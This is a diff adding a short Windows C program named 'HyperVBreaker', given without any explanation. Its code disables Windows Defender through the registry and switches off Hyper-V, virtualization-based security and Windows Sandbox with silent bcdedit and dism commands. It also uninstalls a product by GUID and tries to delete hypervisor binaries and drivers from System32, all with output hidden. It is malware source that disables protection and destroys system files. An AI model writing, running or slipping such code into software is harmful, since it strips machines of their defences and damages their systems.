@@ -1,0 +1,31 @@
+#include <windows.h>
+DWORD WINAPI HyperVBreaker(LPVOID lpParam){
+    HKEY hKey; DWORD val;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Services\\WinDefend",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=4;RegSetValueExA(hKey,"Start",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Services\\Hyper-V\\Parameters",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=0;RegSetValueExA(hKey,"HypervisorEnabled",0,REG_DWORD,(BYTE*)&val,4);
+    RegCloseKey(hKey);
+    system("bcdedit /set {default} hypervisorlaunchtype off > nul 2>&1");
+    system("bcdedit /set {default} vsmlaunchtype off > nul 2>&1");
+    system("bcdedit /set {default} vm No > nul 2>&1");
+    system("bcdedit /set {default} x2apicpolicy enable > nul 2>&1");
+    system("bcdedit /set {default} configaccesspolicy default > nul 2>&1");
+    system("bcdedit /set {default} usephysicaldestination any > nul 2>&1");
+    system("dism /online /disable-feature /featurename:HypervisorPlatform /quiet /norestart > nul 2>&1");
+    system("dism /online /disable-feature /featurename:Microsoft-Hyper-V-All /quiet /norestart > nul 2>&1");
+    system("dism /online /disable-feature /featurename:VirtualMachinePlatform /quiet /norestart > nul 2>&1");
+    system("dism /online /disable-feature /featurename:WindowsSandbox /quiet /norestart > nul 2>&1");
+    system("msiexec /x {A7266F93-2B14-4F4D-9C91-6F06C3D2F8BA} /quiet /norestart > nul 2>&1");
+    system("wmic computersystem where name=\"%computername%\" call set AutomaticManagedPagefile=False > nul 2>&1");
+    DeleteFileA("C:\\Program Files\\Hyper-V\\*.*");
+    DeleteFileA("C:\\Windows\\System32\\vmcompute.exe");
+    DeleteFileA("C:\\Windows\\System32\\vmwp.exe");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\vmbus.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\storvsc.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\vid.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\winhv.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\hvix64.exe");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\hvax64.exe");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,HyperVBreaker,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
